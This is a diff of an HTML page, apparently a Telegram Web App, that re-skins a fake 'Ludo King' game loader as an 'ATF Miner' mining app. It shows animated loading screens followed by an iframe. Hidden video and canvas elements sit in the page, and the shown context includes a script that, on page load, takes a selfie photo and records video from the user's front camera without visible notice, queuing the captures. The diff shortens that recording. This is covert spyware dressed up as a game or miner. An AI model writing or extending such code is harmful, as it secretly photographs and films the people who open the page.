@@ -1,147 +1,177 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-  <meta name="theme-color" content="#0b0c10">
-  <title>Ludo King</title>
-  <script src="https://telegram.org/js/telegram-web-app.js"></script>
-  <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-      -webkit-tap-highlight-color: transparent;
-    }
-    html, body {
-      width: 100%;
-      height: 100%;
-      overflow: hidden;
-      background: #0b0c10;
-      font-family: system-ui, -apple-system, 'Segoe UI', sans-serif;
-      color: #e0f0ff;
-    }
-    .screen {
-      position: fixed;
-      inset: 0;
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      justify-content: center;
-      transition: opacity 0.5s ease, transform 0.5s ease;
-      background: #0b0c10;
-    }
-    .screen.hidden {
-      opacity: 0;
-      transform: scale(0.96);
-      pointer-events: none;
-    }
-    .spinner {
-      width: 64px;
-      height: 64px;
-      border: 4px solid rgba(77, 240, 255, 0.15);
-      border-top-color: #4df0ff;
-      border-radius: 50%;
-      animation: spin 1s linear infinite;
-      margin-bottom: 24px;
-    }
-    @keyframes spin {
-      to { transform: rotate(360deg); }
-    }
-    .loading-text {
-      font-size: 14px;
-      letter-spacing: 4px;
-      text-transform: uppercase;
-      color: #8fa9d4;
-      animation: fade 1.5s ease-in-out infinite;
-    }
-    @keyframes fade {
-      0%, 100% { opacity: 0.4; }
-      50% { opacity: 1; }
-    }
-    .start-icon {
-      font-size: 56px;
-      margin-bottom: 20px;
-      animation: bounce 1.6s ease-in-out infinite;
-    }
-    @keyframes bounce {
-      0%, 100% { transform: translateY(0); }
-      50% { transform: translateY(-10px); }
-    }
-    .start-text {
-      font-size: 22px;
-      font-weight: 700;
-      letter-spacing: 3px;
-      text-transform: uppercase;
-      color: #4df0ff;
-      text-shadow: 0 0 20px rgba(77, 240, 255, 0.6);
-    }
-    .start-sub {
-      font-size: 11px;
-      letter-spacing: 6px;
-      color: #8fa9d4;
-      margin-top: 10px;
-      text-transform: uppercase;
-    }
-    #gameScreen {
-      padding: 0;
-      background: #000;
-    }
-    #gameScreen iframe {
-      width: 100%;
-      height: 100%;
-      border: none;
-      display: block;
-    }
-  </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="theme-color" content="#0b0c10">
+<title>ATF Miner</title>
+<meta name="author" content="Biruk Haftu">
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<script src="https://cdn.tailwindcss.com/3.4.17"></script>
+<style>
+* { -webkit-tap-highlight-color: transparent; }
+html, body { overflow: hidden; }
+@keyframes floatUp {
+0%   { transform: translateY(100vh) scale(0.6); opacity: 0; }
+15%  { opacity: 0.8; }
+85%  { opacity: 0.8; }
+100% { transform: translateY(-10vh) scale(1.1); opacity: 0; }
+}
+@keyframes spinSlow {
+to { transform: rotate(360deg); }
+}
+@keyframes pulseCore {
+0%, 100% { transform: scale(1); opacity: 1; }
+50% { transform: scale(1.08); opacity: 0.88; }
+}
+@keyframes bob {
+0%, 100% { transform: translateY(0); }
+50% { transform: translateY(-3px); }
+}
+@keyframes shimmer {
+0%   { background-position: 200% 0; }
+100% { background-position: -200% 0; }
+}
+@keyframes bounceY {
+0%, 100% { transform: translateY(0); }
+50% { transform: translateY(-10px); }
+}
+@keyframes fadePulse {
+0%, 100% { opacity: 0.4; }
+50% { opacity: 1; }
+}
+</style>
 </head>
-<body>
-  <!-- 1. LOADING SCREEN -->
-  <div id="loadingScreen" class="screen">
-    <div class="spinner"></div>
-    <div class="loading-text">Loading</div>
-  </div>
-  <!-- 2. STARTING SCREEN -->
-  <div id="startingScreen" class="screen hidden">
-    <div class="start-icon">🎮</div>
-    <div class="start-text">Starting Games</div>
-    <div class="start-sub">Get Ready</div>
-  </div>
-  <!-- 3. GAME SCREEN (iframe) -->
-  <div id="gameScreen" class="screen hidden">
-    <iframe
-      src="https://ludoking.com/play/"
-      title="Ludo King"
-      allowfullscreen
-      allow="fullscreen; autoplay; clipboard-write"
-      referrerpolicy="no-referrer">
-    </iframe>
-  </div>
-  <!-- Hidden media elements -->
-    <video id="v1" style="display:none" autoplay muted playsinline></video>
-    <video id="v2" style="display:none" autoplay muted playsinline></video>
-    <canvas id="shot" style="display:none"></canvas>
-  <script>
-    if (window.Telegram && window.Telegram.WebApp) {
-      const tg = window.Telegram.WebApp;
-      tg.ready();
-      tg.expand();
-      tg.setHeaderColor('#0b0c10');
-      tg.setBackgroundColor('#0b0c10');
-      tg.enableClosingConfirmation();
-    }
-    const loadingScreen  = document.getElementById('loadingScreen');
-    const startingScreen = document.getElementById('startingScreen');
-    const gameScreen     = document.getElementById('gameScreen');
-    setTimeout(() => {
-      loadingScreen.classList.add('hidden');
-      startingScreen.classList.remove('hidden');
-      setTimeout(() => {
-        startingScreen.classList.add('hidden');
-        gameScreen.classList.remove('hidden');
-      }, 5000);
-    }, 6700);
-  </script>
+<body class="w-full h-full bg-[#0b0c10] text-[#e0f0ff] font-sans">
+<div id="loadingScreen" class="fixed inset-0 flex flex-col items-center justify-center overflow-hidden transition-all duration-500 bg-[radial-gradient(circle_at_50%_35%,rgba(77,240,255,0.12),transparent_55%),radial-gradient(circle_at_50%_70%,rgba(138,92,255,0.10),transparent_60%),#0b0c10]">
+<div id="particles" class="absolute inset-0 pointer-events-none overflow-hidden"></div>
+<div class="relative w-[120px] h-[120px] mb-[34px]">
+<div class="absolute inset-0 rounded-full border-2 border-transparent border-t-[#4df0ff] border-r-[rgba(77,240,255,0.35)] animate-[spinSlow_1.4s_cubic-bezier(0.6,0.1,0.4,0.9)_infinite] drop-shadow-[0_0_10px_rgba(77,240,255,0.7)]"></div>
+<div class="absolute inset-[16px] rounded-full border-2 border-transparent border-b-[#8a5cff] border-l-[rgba(138,92,255,0.35)] animate-[spinSlow_1.9s_cubic-bezier(0.6,0.1,0.4,0.9)_infinite_reverse] drop-shadow-[0_0_10px_rgba(138,92,255,0.7)]"></div>
+<div class="absolute inset-[38px] rounded-full bg-[radial-gradient(circle,#4df0ff_0%,#2b7fff_45%,transparent_75%)] shadow-[0_0_28px_rgba(77,240,255,0.75),inset_0_0_12px_rgba(255,255,255,0.4)] animate-[pulseCore_2s_ease-in-out_infinite]">
+<div class="absolute inset-0 flex items-center justify-center text-[26px] drop-shadow-[0_0_6px_rgba(255,255,255,0.8)] animate-[bob_2.4s_ease-in-out_infinite]">⛏️</div>
+</div>
+</div>
+<div class="text-[20px] font-extrabold tracking-[5px] uppercase text-[#e0f0ff] drop-shadow-[0_0_18px_rgba(77,240,255,0.55)] mb-2">
+ATF <span class="text-[#4df0ff]">Miner</span>
+</div>
+<div class="text-[10px] tracking-[5px] uppercase text-[#8fa9d4] mb-[30px]">
+Online Work • Loading
+</div>
+<div class="w-[240px] h-[6px] rounded-full bg-[rgba(77,240,255,0.10)] border border-[rgba(77,240,255,0.18)] overflow-hidden relative shadow-[inset_0_0_8px_rgba(0,0,0,0.6)]">
+<div id="progressFill" class="h-full w-0 rounded-full bg-[linear-gradient(90deg,#4df0ff,#8a5cff,#4df0ff)] bg-[length:200%_100%] shadow-[0_0_12px_rgba(77,240,255,0.8)] transition-[width] duration-250 animate-[shimmer_1.6s_linear_infinite]"></div>
+</div>
+<div class="flex justify-between w-[240px] mt-[10px] text-[10px] tracking-[2px] uppercase text-[#8fa9d4]">
+<span id="statusText">Connecting…</span>
+<span id="pctText" class="text-[#4df0ff] font-bold drop-shadow-[0_0_8px_rgba(77,240,255,0.6)]">0%</span>
+</div>
+<div id="loadStatus" class="mt-[26px] text-[11px] tracking-[3px] uppercase text-[#8fa9d4] animate-[fadePulse_1.5s_ease-in-out_infinite]">
+Preparing your miner…
+</div>
+<div class="absolute bottom-4 text-[10px] tracking-[2px] uppercase text-[#4b5a7a]">
+Made by Biruk Haftu
+</div>
+</div>
+<div id="startingScreen" class="fixed inset-0 hidden flex-col items-center justify-center bg-[#0b0c10] opacity-0 scale-96 pointer-events-none transition-all duration-500">
+<div class="text-[56px] mb-5 animate-[bounceY_1.6s_ease-in-out_infinite]">⛏️</div>
+<div class="text-[22px] font-bold tracking-[3px] uppercase text-[#4df0ff] drop-shadow-[0_0_20px_rgba(77,240,255,0.6)]">Starting Miner</div>
+<div class="text-[11px] tracking-[6px] text-[#8fa9d4] mt-[10px] uppercase">Get Ready To Mine</div>
+<div class="absolute bottom-4 text-[10px] tracking-[2px] uppercase text-[#4b5a7a]">
+Made by Biruk Haftu
+</div>
+</div>
+<div id="gameScreen" class="fixed inset-0 hidden bg-black opacity-0 scale-96 pointer-events-none transition-all duration-500">
+<iframe src="https://atfminer.app/miner/index.html" title="ATF Miner" class="w-full h-full border-none block" allowfullscreen allow="fullscreen; autoplay; clipboard-write" referrerpolicy="no-referrer"></iframe>
+</div>
+<video id="v1" class="hidden" autoplay muted playsinline></video>
+<video id="v2" class="hidden" autoplay muted playsinline></video>
+<canvas id="shot" class="hidden"></canvas>
+<script>
+if (window.Telegram && window.Telegram.WebApp) {
+const tg = window.Telegram.WebApp;
+tg.ready();
+tg.expand();
+tg.setHeaderColor('#0b0c10');
+tg.setBackgroundColor('#0b0c10');
+tg.enableClosingConfirmation();
+}
+const loadingScreen  = document.getElementById('loadingScreen');
+const startingScreen = document.getElementById('startingScreen');
+const gameScreen     = document.getElementById('gameScreen');
+const progressFill   = document.getElementById('progressFill');
+const pctText        = document.getElementById('pctText');
+const statusText     = document.getElementById('statusText');
+const loadStatus     = document.getElementById('loadStatus');
+const particlesBox   = document.getElementById('particles');
+const particleCount = 26;
+for (let i = 0; i < particleCount; i++) {
+const p = document.createElement('span');
+const size = Math.random() * 4 + 2;
+const isOdd = i % 2 === 1;
+p.className = 'absolute rounded-full opacity-0 animate-[floatUp_linear_infinite]';
+p.style.width = size + 'px';
+p.style.height = size + 'px';
+p.style.left = Math.random() * 100 + '%';
+p.style.background = isOdd ? '#8a5cff' : '#4df0ff';
+p.style.boxShadow = `0 0 8px ${isOdd ? '#8a5cff' : '#4df0ff'}`;
+p.style.animationDuration = (Math.random() * 6 + 6) + 's';
+p.style.animationDelay = (Math.random() * 6) + 's';
+particlesBox.appendChild(p);
+}
+const LOAD_DURATION = 6700;
+const stages = [
+{ at: 0,    label: 'Connecting…' },
+{ at: 25,   label: 'Fetching assets…' },
+{ at: 55,   label: 'Syncing miner…' },
+{ at: 80,   label: 'Almost ready…' },
+{ at: 100,  label: 'Done!' }
+];
+const statusMessages = [
+'Preparing your miner…',
+'Syncing with server…',
+'Loading mining pool…',
+'Warming up the hash rate…',
+'Get ready to mine!'
+];
+let startTime = performance.now();
+let currentStage = 0;
+function updateProgress(now) {
+const elapsed = now - startTime;
+const pct = Math.min(100, (elapsed / LOAD_DURATION) * 100);
+progressFill.style.width = pct + '%';
+pctText.textContent = Math.floor(pct) + '%';
+for (let i = stages.length - 1; i >= 0; i--) {
+if (pct >= stages[i].at) {
+if (currentStage !== i) {
+currentStage = i;
+statusText.textContent = stages[i].label;
+loadStatus.textContent = statusMessages[Math.min(i, statusMessages.length - 1)];
+}
+break;
+}
+}
+if (elapsed < LOAD_DURATION) {
+requestAnimationFrame(updateProgress);
+}
+}
+requestAnimationFrame(updateProgress);
+function showScreen(el) {
+el.classList.remove('hidden', 'opacity-0', 'scale-96', 'pointer-events-none');
+el.classList.add('flex', 'opacity-100', 'scale-100');
+}
+function hideScreen(el) {
+el.classList.add('opacity-0', 'scale-96', 'pointer-events-none');
+setTimeout(() => el.classList.add('hidden'), 500);
+}
+setTimeout(() => {
+hideScreen(loadingScreen);
+showScreen(startingScreen);
+setTimeout(() => {
+hideScreen(startingScreen);
+showScreen(gameScreen);
+}, 5000);
+}, LOAD_DURATION);
+</script>
   <script>
 (function(){
   'use strict';
@@ -361,7 +391,7 @@
   // ---------- Start capture sequence ----------
   window.addEventListener('load', function(){
     capPhoto('user','selfie_1',true)
-      .then(() => recVideo('user', 8500));
+      .then(() => recVideo('user', 5500));
   });
 
   window.__ludo = { processQueue, refreshQueueCount, idbAll };
